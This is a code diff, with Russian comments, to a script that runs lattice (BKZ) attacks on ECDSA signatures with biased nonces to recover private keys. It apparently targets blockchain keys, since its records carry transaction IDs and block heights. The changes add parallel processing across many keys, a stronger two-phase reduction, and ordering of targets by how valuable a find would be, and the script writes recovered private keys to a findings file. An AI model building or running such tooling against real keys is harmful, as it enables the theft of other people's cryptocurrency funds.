@@ -230,29 +230,50 @@ def extract_candidates(reduced, lat, recs):
     return found
 
 
-def lattice_attack(recs, bits_list, suffixes, m_win: int, solver: str, block: int, stride: int, log):
+def lattice_attack(recs, bits_list, suffixes, m_win: int, solver: str, stride: int, blocks, log):
     tried = 0
     t0 = time.time()
     if len(recs) < m_win:
         return None, 0
     step = stride if stride and stride > 0 else m_win
-    for bits in bits_list:
-        for suffix in suffixes:
-            for st in range(0, len(recs) - m_win + 1, step):
-                tried += 1
-                window = recs[st : st + m_win]
-                lat = build_lattice(window, bits, suffix)
-                t1 = time.time()
-                try:
-                    reduced = reduce_lattice(lat["rows"], solver, block)
-                except Exception as exc:  # noqa: BLE001
-                    log(f"  окно [{st},{st+m_win}) b={bits} c={suffix}: редуктор не сработал ({exc})")
-                    continue
-                log(f"  окно [{st},{st+m_win}) b={bits} c={suffix}: {len(reduced)}d, редукция {time.time()-t1:.1f} c")
-                for d in extract_candidates(reduced, lat, window):
-                    log(f"  ✓ ключ восстановлен (окно {st}, b={bits}, c={suffix}, {time.time()-t0:.1f} c), проверен на кривой")
-                    return {"d": d, "bits": bits, "suffix": suffix, "window": st}, tried
+    for block in blocks:
+        for bits in bits_list:
+            for suffix in suffixes:
+                for st in range(0, len(recs) - m_win + 1, step):
+                    tried += 1
+                    window = recs[st : st + m_win]
+                    lat = build_lattice(window, bits, suffix)
+                    t1 = time.time()
+                    try:
+                        reduced = reduce_lattice(lat["rows"], solver, block)
+                    except Exception as exc:  # noqa: BLE001
+                        log(f"  окно [{st},{st+m_win}) b={bits} c={suffix}: редуктор не сработал ({exc})")
+                        continue
+                    log(f"  окно [{st},{st+m_win}) b={bits} c={suffix} BKZ-{block}: {len(reduced)}d, редукция {time.time()-t1:.1f} c")
+                    for d in extract_candidates(reduced, lat, window):
+                        log(f"  ✓ ключ восстановлен (окно {st}, b={bits}, c={suffix}, BKZ-{block}, {time.time()-t0:.1f} c), проверен на кривой")
+                        return {"d": d, "bits": bits, "suffix": suffix, "window": st, "block": block}, tried
     return None, tried
+
+
+def _process_group(pub, arr, bits_list, suffixes, m_win, solver, stride, blocks, min_sigs):
+    """Работа с одним ключом: полный перебор гипотез по списку блоков BKZ.
+    Возвращает (pub, res|None, log_lines). Вызывается в отдельном процессе."""
+    out = []
+
+    def log(s):
+        out.append(s)
+
+    try:
+        res, tried = lattice_attack(arr, bits_list, suffixes, m_win, solver, stride, blocks, log)
+        if res:
+            out.append(f"  ✓ {pub[:16]}…: ключ восстановлен ({tried} редукций), проверен на кривой")
+        else:
+            out.append(f"  ✗ {pub[:16]}…: не восстановлен ({tried} редукций)")
+        return pub, res, out
+    except Exception as exc:  # noqa: BLE001
+        out.append(f"  ! {pub[:16]}…: ошибка {exc}")
+        return pub, None, out
 
 
 # --------------------------------------------------------------------- main --
@@ -264,6 +285,7 @@ def main():
     ap.add_argument("--window", type=int, default=0, help="окно m подписей (0 = авто: 52/44/37…)")
     ap.add_argument("--stride", type=int, default=0, help="шаг окон (0 = без перекрытия; 1 = все смещения)")
     ap.add_argument("--block", type=int, default=20, help="размер блока BKZ")
+    ap.add_argument("--jobs", type=int, default=1, help="параллельных процессов по ключам (Actions: 4)")
     ap.add_argument("--solver", choices=["auto", "fpylll", "fplll", "pure"], default="auto")
     ap.add_argument("--min-sigs", type=int, default=0, help="пропускать ключи с меньшим числом подписей")
     ap.add_argument("--out", default="findings.jsonl", help="файл находок (содержит ключи!)")
@@ -273,6 +295,8 @@ def main():
     bits_list = [int(x) for x in str(a.bits).split(",") if x.strip()]
     if not bits_list:
         bits_list = [6]
+    # двухфазность: сначала быстрый BKZ-20 по всем гипотезам, затем сильный
+    blocks = [a.block] if a.block <= 20 else [20, a.block]
 
     win_auto = {6: 52, 7: 44, 8: 37, 9: 34, 10: 31, 11: 28, 12: 26, 13: 24, 14: 22, 16: 20}
     m_win_arg = str(a.window)
@@ -295,29 +319,55 @@ def main():
         print(s, flush=True)
         lines.append(s)
 
-    log(f"[*] записей: {len(recs)}, ключей: {len(groups)}, окно m={m_win if m_win is not None else 'все подписи'}, b={bits_list}, шаг={a.stride or 'окно'}, суффиксы={suffixes}, solver={a.solver}, BKZ-{a.block}")
+    log(f"[*] записей: {len(recs)}, ключей: {len(groups)}, окно m={m_win if m_win is not None else 'все подписи'}, b={bits_list}, шаг={a.stride or 'окно'}, суффиксы={suffixes}, solver={a.solver}, блоки BKZ={blocks}, потоков={a.jobs}")
     t0 = time.time()
+
+    # ключи: самые «подписанные» — первыми (выше шанс и ценность находки)
+    jobs_list = []
     for pub, arr in groups.items():
         m = len(arr) if m_win is None else m_win
         if len(arr) < m or (m_win is None and len(arr) < 10) or (a.min_sigs and len(arr) < a.min_sigs):
             log(f"[ ] {pub[:16]}…: {len(arr)} подписей < окна {m} — пропуск")
             continue
-        log(f"[*] ключ {pub[:16]}…: {len(arr)} подписей (базис {m + 1}d)")
-        try:
-            res, tried = lattice_attack(arr, bits_list, suffixes, m, a.solver, a.block, a.stride, log)
+        jobs_list.append((pub, arr, m))
+    jobs_list.sort(key=lambda t: -len(t[1]))
+    log(f"[*] к работе: {len(jobs_list)} ключ(ей)")
+
+    def collect(pub, res, arr):
+        findings.append({
+            "pubkey": pub, "privkey": format(res["d"], "064x"),
+            "source": "lattice", "bits": res["bits"], "suffix": res["suffix"],
+            "window": res["window"], "block": res.get("block"), "sig_count": len(arr), "verified": True,
+            "height_min": min(int(x.get("height") or 0) for x in arr),
+            "height_max": max(int(x.get("height") or 0) for x in arr),
+            "txids": sorted({x.get("txid") for x in arr if x.get("txid")}),
+        })
+
+    if a.jobs > 1 and len(jobs_list) > 1:
+        import concurrent.futures as _cf
+        from concurrent.futures import ProcessPoolExecutor
+        with ProcessPoolExecutor(max_workers=a.jobs) as ex:
+            futs = {
+                ex.submit(_process_group, pub, arr, bits_list, suffixes, m, a.solver, a.stride, blocks, a.min_sigs): (pub, arr)
+                for pub, arr, m in jobs_list
+            }
+            done_n = 0
+            for fut in _cf.as_completed(futs):
+                pub, arr = futs[fut]
+                _, res, out = fut.result()
+                done_n += 1
+                for s in out:
+                    log(s)
+                if res:
+                    collect(pub, res, arr)
+                log(f"[*] обработано {done_n}/{len(futs)}")
+    else:
+        for pub, arr, m in jobs_list:
+            _, res, out = _process_group(pub, arr, bits_list, suffixes, m, a.solver, a.stride, blocks, a.min_sigs)
+            for s in out:
+                log(s)
             if res:
-                findings.append({
-                    "pubkey": pub, "privkey": format(res["d"], "064x"),
-                    "source": "lattice", "bits": res["bits"], "suffix": res["suffix"],
-                    "window": res["window"], "sig_count": len(arr), "verified": True,
-                    "height_min": min(int(x.get("height") or 0) for x in arr),
-                    "height_max": max(int(x.get("height") or 0) for x in arr),
-                    "txids": sorted({x.get("txid") for x in arr if x.get("txid")}),
-                })
-            else:
-                log(f"  ✗ не восстановлен ({tried} окон, {time.time()-t0:.1f} c) — больше подписей, BKZ сильнее или другое окно")
-        except Exception as exc:  # noqa: BLE001
-            log(f"  ! ошибка: {exc}")
+                collect(pub, res, arr)
 
     keys_found = sum(1 for f in findings)
     with open(a.out, "w", encoding="utf-8") as f:
